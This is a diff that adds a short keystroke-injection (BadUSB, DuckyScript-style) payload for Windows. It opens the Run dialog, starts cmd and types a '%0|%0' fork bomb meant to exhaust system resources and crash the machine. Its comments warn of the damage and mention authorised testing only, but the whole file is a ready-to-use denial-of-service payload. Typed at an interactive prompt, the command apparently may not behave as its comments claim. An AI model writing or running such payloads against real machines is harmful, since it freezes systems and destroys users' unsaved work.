@@ -1,0 +1,16 @@
+REM Fork Bomb - System Resource Exhaustion
+REM WARNING: EXTREMELY DESTRUCTIVE! WILL CRASH THE SYSTEM!
+REM This payload rapidly spawns processes until system resources are exhausted
+REM Target: Windows
+REM NOTE: ONLY use on systems you own or have explicit authorization to test
+REM WILL CAUSE SYSTEM FREEZE/CRASH - UNSAVED WORK WILL BE LOST!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 700
+REM Classic Windows fork bomb - extremely fast
+STRING %0|%0
+ENTER
